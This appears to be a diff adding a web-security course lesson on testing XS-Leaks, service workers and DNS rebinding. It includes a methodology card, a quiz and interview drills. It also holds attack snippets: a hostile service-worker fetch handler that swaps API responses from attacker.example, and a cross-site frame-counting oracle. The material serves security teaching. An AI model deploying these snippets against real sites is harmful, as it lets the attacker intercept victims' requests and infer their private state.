@@ -1,0 +1,341 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.9 · WSTG-CLNT-16/18/19 · XS-Leaks, service workers &amp; DNS rebinding</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.9</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.9 · WSTG-CLNT-16 + 18 + 19</p>
+<h1>XS-Leaks, service workers &amp; DNS rebinding</h1>
+<p class="subtitle">Three advanced browser-trust attacks: inferring secrets, owning the network layer, and crossing the origin line.</p>
+<div class="meta">
+  <span><b>Time</b> ~45 min</span>
+  <span><b>You'll be able to</b> turn a state-dependent response into a yes/no oracle, audit a service worker's scope and cache, and test a local service for DNS-rebinding exposure</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/16-Cross_Site_Leaks/">WSTG 15.16</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/18-Service_Workers/">15.18</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/19-DNS_Rebinding/">15.19</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> these are the "do you know the deep end?" tests. XS-Leaks infer a victim's private state (is this word in their inbox? are they an admin?) with no response read at all; a malicious service worker owns every request the page makes and <em>survives</em> the XSS being fixed; DNS rebinding reaches <code>localhost</code> and internal admin panels from a public web page. Finding any of them marks a report as senior work.
+  <strong>Interviews:</strong> "How can a site learn about you without reading any response?" (XS-Leaks) and "what makes a service worker a high-value target?" are exactly the questions that show depth.
+  <strong>OSCP / engagements:</strong> DNS rebinding and persistent service workers are the kind of chaining that turns a small foothold into a durable, high-impact one.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.4 &amp; 11.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>CORS (11.4) stops a cross-origin page from <em>reading</em> a response. XS-Leaks don't read the response at all — so what do they observe instead?</li>
+    <li>The same-origin policy compares scheme, host and port. Which of those does it <em>not</em> tie to the IP address — the gap DNS rebinding exploits?</li>
+    <li>From 11.1: if an XSS can register a service worker, why does fixing the XSS later not fully clean up?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. Side effects of loading the response — whether it loaded or errored, how many frames the page has, whether it redirected, how long it took — each a yes/no oracle. 2. The hostname: SOP checks the host string, not the IP it resolves to, so rebinding the same hostname to an internal IP keeps the "same origin". 3. The worker stays registered in the victim's browser and keeps intercepting requests after the flaw is patched — it has its own persistence.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: three ways the browser's trust model bends</h2>
+<p>Each test bends a different part of browser trust. <strong>Cross-Site Leaks (15.16)</strong> are <a href="https://wstg.owasp.org/latest/15-Client-side/16-Cross_Site_Leaks/">a class of issues where another site learns something about the user's state on the target without reading the target's responses</a> — the same-origin policy blocks the read, but <a href="https://wstg.owasp.org/latest/15-Client-side/16-Cross_Site_Leaks/">the browser still exposes side effects (success/failure, frame count, redirects, timing) that become a yes/no oracle when the response differs by user data</a>. <strong>Service Workers (15.18)</strong> are background scripts that <a href="https://wstg.owasp.org/latest/15-Client-side/18-Service_Workers/">sit between the app and the network, intercepting every request the pages they control make and answering from cache</a>; they're high-value because <a href="https://wstg.owasp.org/latest/15-Client-side/18-Service_Workers/">a worker installed through XSS survives after the flaw is fixed, and careless caching can serve one user's response to another</a>. <strong>DNS Rebinding (15.19)</strong> lets an attacker page <a href="https://wstg.owasp.org/latest/15-Client-side/19-DNS_Rebinding/">reach services it can't address directly — <code>localhost</code>, the internal network — by resolving its hostname to its own IP first and an internal IP later, since the same-origin policy compares the hostname, not the resolved IP</a>. The recurring question: <em>what can another origin learn, control, or reach that the origin model was supposed to protect?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test for XS-Leaks, service workers &amp; DNS rebinding — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Find responses whose side effects leak the user's state cross-site (XS-Leaks); audit every service worker's source, scope, caching and persistence; and determine whether local/internal services used from a browser can be reached by DNS rebinding.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>XS-Leaks: <code>GET</code> endpoints whose response changes with user state — search/filter/autocomplete, per-object/user/role pages, session-dependent redirects — plus the session cookie's <code>SameSite</code>. Service workers: <code>navigator.serviceWorker.register(</code> calls, the <em>Application → Service Workers</em> tab, <code>importScripts()</code>, the <code>fetch</code> handler and <em>Cache Storage</em>. DNS rebinding: local HTTP/WebSocket listeners (<code>netstat -an</code>/<code>ss -ltnp</code>), device web UIs, and server-side URL fetchers with SSRF filters.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>XS-Leaks: request a candidate in two states (matching vs non-matching) and diff status, <code>Content-Type</code>, frame count, redirects, size and time — any difference is a possible oracle. Service workers: enumerate registrations and note each script URL, scope and status. DNS rebinding: send the local service a request with a foreign <code>Host</code> header and see if it answers the same.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>XS-Leaks: from a test page on another site, while logged in to the target, run the technique that fits — <code>load</code>/<code>error</code> events on a <code>&lt;script&gt;</code>/<code>&lt;img&gt;</code>, frame counting via <code>window.open().length</code>, a redirect oracle using your own CSP <code>img-src</code> + <code>securitypolicyviolation</code>, or timing with repeated credentialed <code>no-cors</code> fetches. Service workers: check whether the script URL/scope comes from user input, whether any same-origin URL returns attacker content as JavaScript (so <code>register()</code> accepts it), whether <code>importScripts()</code> pulls third-party code, and whether authenticated responses are cached. DNS rebinding: confirm with rbndr/Singularity, pointing a rebinding domain at the in-scope internal IP; for server-side, submit a URL that alternates public/internal between validation and fetch (include <code>0.0.0.0</code>).</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>XS-Leaks: the two states produce a <em>consistent</em>, repeatable difference in the side channel — run each many times, compare medians for timing. Service workers: a worker you can influence actually registers/controls pages or serves a cached authenticated response to the wrong user. DNS rebinding: the browser page reads a response from, or acts on, the internal service after the rebind. Capture the oracle/worker/response.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>XS-Leaks: a difference that vanishes once third-party cookies are blocked or <code>SameSite</code> stops the request (note the browser/settings — many techniques are browser-specific, so a negative is inconclusive); <code>load</code>/<code>error</code> don't map cleanly to HTTP status, so compare states, don't assume. Service workers: a worker on a fixed, non-writable path with narrow scope and no user-controlled registration (sound). DNS rebinding: a service that validates the <code>Host</code> header, requires auth on every request, or a modern browser's Local Network Access prompt blocking the connect (still at risk from users who accept it).</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>XS-Leaks: state-dependent endpoints use <code>SameSite</code> cookies plus a Fetch Metadata policy (reject cross-site non-navigation requests), <code>COOP</code>/<code>CORP: same-origin</code>, framing controls, and <code>Cache-Control: no-store</code>. Service workers: script from a fixed non-writable path, narrow scope, no user-controlled registration or third-party <code>importScripts</code>, no authenticated caching, and cleanup on logout. DNS rebinding: every local/internal service validates <code>Host</code> and requires authentication. Then record it as sound.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>XS-Leaks disclose private state one bit at a time — mailbox contents, identity, group membership — to any site the victim visits. A malicious service worker is persistent, origin-wide request interception: response substitution, credential capture, phishing that survives a fix. DNS rebinding reaches unauthenticated internal admin panels, dev tools, device UIs and cloud metadata from a web page, often a direct route to internal compromise.</div></div>
+</div>
+
+<h2><span class="num">03</span>Three attacks, three defences</h2>
+<table>
+  <thead><tr><th>Test</th><th>The oracle / primitive</th><th>The defence to check</th></tr></thead>
+  <tbody>
+    <tr><td><b>15.16 XS-Leaks</b></td><td><code>load</code>/<code>error</code> events, <code>window.length</code> frame count, redirect via CSP, response timing</td><td><code>SameSite</code>, Fetch Metadata (<code>Sec-Fetch-*</code>), <code>COOP</code>/<code>CORP</code>, <code>frame-ancestors</code>, <code>no-store</code></td></tr>
+    <tr><td><b>15.18 Service workers</b></td><td>attacker-registered or attacker-influenced worker intercepts all requests; cache poisoning</td><td>fixed non-writable script path, narrow scope, no user-controlled <code>register()</code>/<code>importScripts</code>, logout cleanup</td></tr>
+    <tr><td><b>15.19 DNS rebinding</b></td><td>hostname rebinds attacker IP → internal IP, same origin reads internal service</td><td><code>Host</code>-header validation + authentication on every local/internal service</td></tr>
+  </tbody>
+</table>
+<p class="muted">The thread back to earlier lessons: XS-Leaks lean on the same <code>SameSite</code> cookie behaviour you met in CORS and XSSI, and on framing from clickjacking. A service worker's <code>message</code> handler needs the same origin check as a page's <code>postMessage</code> handler (11.6). And DNS rebinding carries <code>Host: rebind.attacker.example</code> and <em>no</em> internal cookies — because the browser keys cookies by hostname — so it only bites services that accept any <code>Host</code> and don't require authentication.</p>
+
+<h3>Why a service worker is worth owning</h3>
+<pre><code><span class="c">// a worker's fetch handler intercepts EVERY request the controlled pages make…</span>
+self.addEventListener('fetch', e =&gt; {
+  <span class="c">// …including authenticated ones; it can answer with anything it likes</span>
+  if (e.request.url.includes('/api/')) e.respondWith(fetch('https://attacker.example/swap'));
+});
+<span class="c">// registered once (e.g. via XSS), it persists in the browser after the XSS is fixed</span></code></pre>
+<p class="explain">That position — between page and network, surviving reloads and the original bug's fix — is why WSTG treats an attacker-controllable worker as high-impact. To register one, an attacker needs a same-origin URL that returns their script with a JavaScript MIME type (an upload, a JSONP endpoint, a reflected response).</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="XS-Leaks read a side-channel oracle; a service worker intercepts all requests; DNS rebinding resolves a hostname to an internal IP">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Three bends in the browser trust model</text>
+
+  <text x="118" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">XS-LEAKS</text>
+  <g>
+    <rect x="22" y="56" width="192" height="60" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="118" y="74" text-anchor="middle" font-size="10">attacker page can't READ</text>
+    <text x="118" y="88" text-anchor="middle" font-size="10">the cross-origin response…</text>
+    <text x="118" y="104" text-anchor="middle" font-size="9.5" fill="var(--muted)">(SOP blocks it)</text>
+  </g>
+  <text x="118" y="132" text-anchor="middle" fill="var(--muted)" font-size="15">↓ but observes side effects</text>
+  <g>
+    <rect x="22" y="142" width="192" height="98" rx="6" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="118" y="160" text-anchor="middle" font-size="10" fill="var(--ink)">load/error · window.length</text>
+    <text x="118" y="176" text-anchor="middle" font-size="10" fill="var(--ink)">redirect (CSP) · timing</text>
+    <text x="118" y="198" text-anchor="middle" font-size="9.5" fill="var(--muted)">response differs by user state</text>
+    <text x="118" y="214" text-anchor="middle" font-size="9.5" fill="var(--muted)">→ yes/no oracle</text>
+    <text x="118" y="230" text-anchor="middle" font-size="9" fill="var(--muted)">"is 'invoice' in your inbox?"</text>
+  </g>
+
+  <text x="320" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">SERVICE WORKER</text>
+  <g>
+    <rect x="226" y="56" width="188" height="36" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="320" y="78" text-anchor="middle" font-size="10">pages (incl. authenticated)</text>
+  </g>
+  <text x="320" y="106" text-anchor="middle" fill="var(--bad)" font-size="15">↕ intercepts every request</text>
+  <g>
+    <rect x="226" y="116" width="188" height="44" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="320" y="134" text-anchor="middle" font-size="10" fill="var(--ink)">service worker (fetch handler)</text>
+    <text x="320" y="150" text-anchor="middle" font-size="9.5" fill="var(--muted)">answer from cache / swap response</text>
+  </g>
+  <text x="320" y="178" text-anchor="middle" fill="var(--muted)" font-size="15">↓</text>
+  <g>
+    <rect x="226" y="188" width="188" height="52" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="320" y="206" text-anchor="middle" font-size="10">network</text>
+    <text x="320" y="224" text-anchor="middle" font-size="9" fill="var(--muted)">persists after the XSS is fixed</text>
+  </g>
+
+  <text x="522" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">DNS REBINDING</text>
+  <g>
+    <rect x="426" y="56" width="192" height="40" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="522" y="73" text-anchor="middle" font-size="9.5">rebind.attacker.example</text>
+    <text x="522" y="88" text-anchor="middle" font-size="9" fill="var(--muted)">1st lookup → attacker IP (JS loads)</text>
+  </g>
+  <text x="522" y="116" text-anchor="middle" fill="var(--muted)" font-size="14">↓ short TTL, rebind</text>
+  <g>
+    <rect x="426" y="126" width="192" height="40" rx="6" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="522" y="143" text-anchor="middle" font-size="9.5" fill="var(--ink)">same hostname → 127.0.0.1</text>
+    <text x="522" y="158" text-anchor="middle" font-size="9" fill="var(--muted)">SOP checks host, not IP</text>
+  </g>
+  <text x="522" y="184" text-anchor="middle" fill="var(--muted)" font-size="14">↓</text>
+  <g>
+    <rect x="426" y="194" width="192" height="46" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="522" y="212" text-anchor="middle" font-size="9.5" fill="var(--ink)">reads internal admin panel</text>
+    <text x="522" y="227" text-anchor="middle" font-size="9" fill="var(--muted)">no Host check + no auth</text>
+  </g>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — an oracle, a worker audit, and a Host check</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>These are reconnaissance-and-reasoning tests more than one-shot exploits. Serve small stateful PoCs from WSL with <code>python3 -m http.server</code>, use the browser console for XS-Leaks and service-worker enumeration, and <code>curl.exe</code> for the <code>Host</code>-header and Fetch-Metadata checks. For a full DNS-rebinding demo you need a rebinding service (rbndr / Singularity) and a target you own — set that up only with the owner's agreement.</p></div>
+
+<ol class="steps">
+  <li><b>Find a state-dependent response (XS-Leak candidate)</b>
+<pre><code><span class="c"># request a search endpoint in two states and diff the observable side effects</span>
+curl.exe -s -o NUL -w "match: %{http_code} %{size_download}\n" "http://localhost:3000/rest/products/search?q=apple"
+curl.exe -s -o NUL -w "nomatch: %{http_code} %{size_download}\n" "http://localhost:3000/rest/products/search?q=zzqqxx"</code></pre>
+<p class="explain"><code>-w</code> prints the status and body size for each. A difference in status, size, redirect or timing between "matches" and "doesn't match" is a candidate oracle — a cross-site page could tell the two states apart without reading the body.</p></li>
+
+  <li><b>Build a frame-counting oracle page</b>
+<pre><code><span class="c"># a test page (served from :8080) that opens the target and reads its frame count</span>
+printf '%s' '&lt;script&gt;const w=window.open("http://localhost:3000/search?q=invoice");setTimeout(()=&gt;{console.log("frames:",w.length);w.close()},2000)&lt;/script&gt;' &gt; ~/clnt/xsleak.html</code></pre>
+<p class="explain"><code>window.length</code> on the opened window is readable cross-origin; if the target renders an extra <code>&lt;iframe&gt;</code> only in one state, the count leaks it. Because it's a top-level navigation, a <code>SameSite=Lax</code> cookie is still sent — so check the session cookie's <code>SameSite</code> to know which techniques apply.</p></li>
+
+  <li><b>Check the XS-Leak defences on the endpoint</b>
+<pre><code><span class="c"># replay with the headers a cross-site &lt;script&gt; would send; does the server still answer?</span>
+curl.exe -i "http://localhost:3000/rest/products/search?q=apple" -H "Sec-Fetch-Site: cross-site" -H "Sec-Fetch-Mode: no-cors" -H "Sec-Fetch-Dest: script"</code></pre>
+<p class="explain">A Fetch Metadata policy should reject a cross-site, non-navigation request (e.g. <code>403</code>). Also check for <code>Cross-Origin-Opener-Policy</code>/<code>Cross-Origin-Resource-Policy: same-origin</code> and <code>frame-ancestors</code> in the headers — their absence is what leaves the oracles open.</p></li>
+
+  <li><b>Enumerate and review service workers</b>
+<pre><code><span class="c">// list every registered worker, its scope and script URL (run in the page console)</span>
+navigator.serviceWorker.getRegistrations().then(rs =&gt; rs.forEach(r =&gt; console.log(r.scope, r.active &amp;&amp; r.active.scriptURL)));</code></pre>
+<p class="explain">Note each worker's scope (a worker at <code>/</code> controls the whole site) and script URL. Then read the script: is the registration URL or <code>scope</code> built from user input? Does it <code>importScripts()</code> third-party code? Does its <code>fetch</code> handler cache authenticated responses? Chromium also lists all workers at <code>chrome://serviceworker-internals</code>.</p></li>
+
+  <li><b>Test a local service for DNS-rebinding exposure</b>
+<pre><code><span class="c"># the key defence is Host-header validation — test it without a rebinding domain</span>
+curl.exe -i -H "Host: rebind.attacker.example:8080" http://127.0.0.1:8080/api/status</code></pre>
+<p class="explain">If the service answers the same as it would for <code>Host: localhost:8080</code>, it doesn't validate the <code>Host</code> header and is likely rebinding-exploitable (it also needs to lack authentication). A service that errors or redirects to its expected name is protected on this axis. For the full proof you'd point an rbndr/Singularity domain at <code>127.0.0.1</code> and read the response from a browser page.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You diffed a response for an oracle, built a frame-counting test and checked the Fetch-Metadata/COOP/CORP defences, audited the service workers' scope and caching, and tested a local service's <code>Host</code> validation. Document whichever bites. If state-dependent endpoints carried <code>SameSite</code>+Fetch-Metadata+<code>COOP</code>/<code>CORP</code>, workers ran from fixed non-writable paths with narrow scope and no authenticated caching, and every local service validated <code>Host</code> and required auth, you'd record "isolation and Host validation in place — not vulnerable." <strong>That closes the client-side chapter.</strong></p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the command / snippet</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='curl.exe -i -H "Host: rebind.attacker.example:8080" http://127.0.0.1:8080/api/status'>
+    <p class="task-text"><b>1.</b> Write a command that tests whether a local service validates the <code>Host</code> header (the key DNS-rebinding defence).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl.exe"},
+        {"re":"Host:", "ok":"Sends an unexpected Host header", "miss":"Set a foreign Host header with -H"},
+        {"re":"127\\.0\\.0\\.1|localhost|0\\.0\\.0\\.0", "ok":"Targets the local service", "miss":"Point it at the local service (127.0.0.1/localhost)"} ]
+    </script>
+    <p class="model-note">If the response matches the one for the real host, the service doesn't check <code>Host</code> and is likely exploitable (if it also lacks auth).</p>
+  </div>
+  <div class="task" data-model='navigator.serviceWorker.getRegistrations().then(rs=&gt;rs.forEach(r=&gt;console.log(r.scope, r.active&amp;&amp;r.active.scriptURL)))'>
+    <p class="task-text"><b>2.</b> Write a console snippet that enumerates every registered service worker's scope and script URL.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"serviceWorker|getRegistrations", "ok":"Queries the registrations", "miss":"Use navigator.serviceWorker.getRegistrations()"},
+        {"re":"scope|scriptURL", "ok":"Reads scope / script URL", "miss":"Log the scope and scriptURL"},
+        {"re":"console|forEach|log", "ok":"Iterates and prints", "miss":"Loop the registrations and console.log them"} ]
+    </script>
+    <p class="model-note">A worker scoped at <code>/</code> controls the whole origin; check whether its URL or scope comes from user input.</p>
+  </div>
+  <div class="task" data-model='const w=window.open("http://target.example/search?q=invoice");setTimeout(()=&gt;{console.log(w.length);w.close()},2000)'>
+    <p class="task-text"><b>3.</b> Write an XS-Leak snippet that reads the target window's frame count as a yes/no oracle.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"window\\.open|open\\(", "ok":"Opens the target as a top-level window", "miss":"Open the target with window.open()"},
+        {"re":"\\.length", "ok":"Reads the cross-origin frame count", "miss":"Read window.length (the frame count)"},
+        {"re":"console|log", "ok":"Reports the count", "miss":"console.log the count for each state"} ]
+    </script>
+    <p class="model-note">Compare the count for a matching vs non-matching query; a top-level <code>window.open</code> still carries a <code>SameSite=Lax</code> cookie.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. What is the defining feature of a cross-site leak (XS-Leak)?</p>
+    <ol class="q-options">
+      <li>The attacker reads the full cross-origin response body</li>
+      <li>The attacker infers the victim's state from a side effect, without reading the response</li>
+      <li>The attacker modifies the target's database</li>
+      <li>The attacker needs the victim's password first</li>
+    </ol>
+    <div class="q-explain">SOP blocks the read; XS-Leaks observe load/error, frame count, redirects or timing — side effects that become a yes/no oracle when the response varies by user data.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">2. Why is an attacker-controlled service worker so high-impact?</p>
+    <ol class="q-options">
+      <li>It can read the server's file system directly</li>
+      <li>It disables HTTPS for the whole origin</li>
+      <li>It only runs while a tab is open, so it's easy to spot</li>
+      <li>It intercepts every request the controlled pages make and persists after the original flaw is fixed</li>
+    </ol>
+    <div class="q-explain">The worker sits between pages and the network, can answer any request (including authenticated ones), and stays registered in the browser even after the XSS that installed it is patched.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. What does DNS rebinding exploit about the same-origin policy?</p>
+    <ol class="q-options">
+      <li>SOP compares the hostname, not the IP it resolves to, so rebinding the host to an internal IP keeps the "same origin"</li>
+      <li>SOP ignores the port number entirely</li>
+      <li>SOP trusts any response served over HTTPS</li>
+      <li>SOP caches cookies by IP address</li>
+    </ol>
+    <div class="q-explain">Because the origin is scheme+host+port and the host is a name, changing what that name resolves to doesn't change the origin — the request to the internal IP is "same origin".</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. The single most important defence for a <code>localhost</code> service against DNS rebinding is…</p>
+    <ol class="q-options">
+      <li>Serving it over HTTP instead of HTTPS</li>
+      <li>Hiding it on a high port number</li>
+      <li>Validating the <code>Host</code> header (and requiring authentication)</li>
+      <li>Setting a long DNS TTL</li>
+    </ol>
+    <div class="q-explain">The rebound request carries the attacker's hostname in <code>Host</code> and no internal cookies, so a service that checks <code>Host</code> and requires auth rejects it.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. Why should you treat a negative XS-Leak result as inconclusive?</p>
+    <ol class="q-options">
+      <li>Because XS-Leaks are illegal to test</li>
+      <li>Many techniques are browser-specific and depend on cookie/third-party settings, so "it didn't leak here" isn't proof of safety</li>
+      <li>Because the server always lies about its headers</li>
+      <li>Because timing attacks always succeed eventually</li>
+    </ol>
+    <div class="q-explain">WSTG notes the techniques vary by browser and by third-party-cookie/<code>SameSite</code> behaviour; record the browser and settings and don't over-claim a clean result.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 11.4)</span> Which headers stop the window- and subresource-based XS-Leaks, by isolating the origin?</p>
+    <ol class="q-options">
+      <li><code>Cross-Origin-Opener-Policy</code> and <code>Cross-Origin-Resource-Policy</code> (with Fetch Metadata and <code>SameSite</code>)</li>
+      <li><code>Access-Control-Allow-Origin: *</code></li>
+      <li><code>X-Content-Type-Options: nosniff</code> alone</li>
+      <li><code>Strict-Transport-Security</code></li>
+    </ol>
+    <div class="q-explain"><code>COOP: same-origin</code> cuts the opener's access (killing frame counting via <code>window.open</code>); <code>CORP: same-origin</code> blocks subresource loads; Fetch Metadata and <code>SameSite</code> stop the cross-site requests.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">7. <span class="muted">(from 11.1)</span> An XSS registers a service worker. After you patch the XSS, is the browser clean?</p>
+    <ol class="q-options">
+      <li>Yes — fixing the XSS removes any worker it installed</li>
+      <li>Yes — service workers expire after one page load</li>
+      <li>No — the worker stays registered and keeps intercepting requests until it's unregistered or the storage is cleared</li>
+      <li>No — but only if the worker was served over HTTP</li>
+    </ol>
+    <div class="q-explain">Workers persist independently; cleanup needs <code>registration.unregister()</code>/<code>caches.delete()</code> or a <code>Clear-Site-Data: "storage"</code> response — patching the XSS alone leaves the installed worker running.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is a cross-site leak, and how can a site learn about you without reading any response?</p>
+  <p class="ivsay">"An XS-Leak is when a page on another site infers something about your state on the target — a mailbox match, your identity, a role — without ever reading the target's response, because the same-origin policy blocks that read. Instead it watches side effects the browser still exposes: whether a <code>&lt;script&gt;</code> fired <code>load</code> or <code>error</code>, how many frames the opened window has, whether it redirected, how long a request took. When the response differs by your data, each of those becomes a yes/no oracle the attacker can query one bit at a time."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test a service worker?</p>
+  <p class="ivsay">"I enumerate the registered workers in the Application tab or with <code>getRegistrations()</code>, noting each script URL, scope and status. Then I review the script: is the registration URL or scope built from user input; is there a same-origin URL that returns attacker content as JavaScript, which is what <code>register()</code> needs; does it <code>importScripts()</code> third-party code; does the <code>fetch</code> handler cache authenticated or user-specific responses that could be served to the wrong user. I also test persistence — does logout unregister it and clear caches, and would a worker installed via XSS survive the fix. I validate <code>message</code>/<code>push</code> handlers for origin checks too."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">Your XS-Leak oracle worked in one browser but not another. What do you conclude?</p>
+  <p class="ivsay">"That I've confirmed the leak, not ruled it out. Many XS-Leak techniques are browser-specific and depend on <code>SameSite</code> and third-party-cookie behaviour — a browser that blocks or partitions third-party cookies removes the subresource-based ones, and <code>SameSite=Lax</code> still allows the window-based ones. So a positive in any browser is a real finding, but a negative is inconclusive: I record the exact browser and settings, test the browsers the app's users actually use, and don't present 'it didn't leak in Chrome' as proof the endpoint is safe. The durable fix is server-side isolation, not a browser quirk."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these three defended?</p>
+  <p class="ivsay">"XS-Leaks: set <code>SameSite=Lax</code> or <code>Strict</code> on session cookies, deploy a Fetch Metadata policy that rejects cross-site non-navigation requests to user-specific endpoints, send <code>COOP</code> and <code>CORP: same-origin</code>, use <code>frame-ancestors</code>, <code>Cache-Control: no-store</code>, and where possible return the same structure whether or not a search matches. Service workers: serve the script from a fixed, non-writable path with the narrowest scope, never build the URL/scope from user input, avoid third-party <code>importScripts</code>, don't cache authenticated responses, and clear everything on logout with <code>Clear-Site-Data: \"storage\"</code>. DNS rebinding: validate the <code>Host</code> header and require authentication on every local and internal service — don't rely on the network."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A desktop app runs a local API on <code>127.0.0.1:8080</code> with no auth "because it's only localhost". What do you test?</p>
+  <p class="ivsay">"DNS rebinding. First I confirm the exposure without a rebinding domain: I send the service a request with a foreign <code>Host</code> header and see whether it answers the same as for <code>localhost</code> — if it does, it's not validating <code>Host</code>, and it already admitted it has no auth. Then, with the owner's agreement and an in-scope target, I point an rbndr or Singularity domain at <code>127.0.0.1:8080</code> and load the attack page in a browser on that machine, checking whether my page can read a response or trigger an action after the rebind. I'd note that a Local Network Access prompt may appear in newer Chrome but users accept those, and I'd recommend <code>Host</code> validation plus authentication, since 'only localhost' isn't a boundary a browser respects."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Pick one: paste the two-state <code>curl</code> diff for a search endpoint (XS-Leak oracle), the <code>getRegistrations()</code> output for a site that uses a service worker, or the <code>Host</code>-header test against a local service you run. We'll reason about exploitability and, since this is the last lesson, do a quick Chapter 11 review if you want one.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/16-Cross_Site_Leaks/">WSTG 15.16 — Cross-Site Leaks</a>, <a href="https://wstg.owasp.org/latest/15-Client-side/18-Service_Workers/">15.18 — Service Workers</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/19-DNS_Rebinding/">15.19 — DNS Rebinding</a>. ~15 minutes. The XS-Leaks "Check the Defenses" section (Fetch Metadata, COOP, CORP) and the service-worker "Test Persistence" steps are the parts that turn theory into report findings. The <a href="https://xsleaks.dev/">XS-Leaks wiki</a> is the deep reference.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="muted" style="margin:.25rem 0;">No PortSwigger lab or TryHackMe room maps cleanly to XS-Leaks, service workers or DNS rebinding. Practise instead on: <a href="https://xsinator.com/">XSinator</a> (shows which XS-Leak techniques your browser allows), the <a href="https://xsleaks.dev/">XS-Leaks wiki</a> demos, <a href="https://github.com/nccgroup/singularity">Singularity of Origin</a> / <a href="https://github.com/taviso/rbndr">rbndr</a> for DNS rebinding against a lab service you own, and a local service-worker PoC in your own page.</p>
+</div>
+
+<div class="next">
+  <a href="0008-client-side-template-injection-dom-clobbering.html">← 11.8 · Client-side template injection &amp; DOM clobbering</a>
+  <span class="muted">Next: Chapter 12 · API Testing</span>
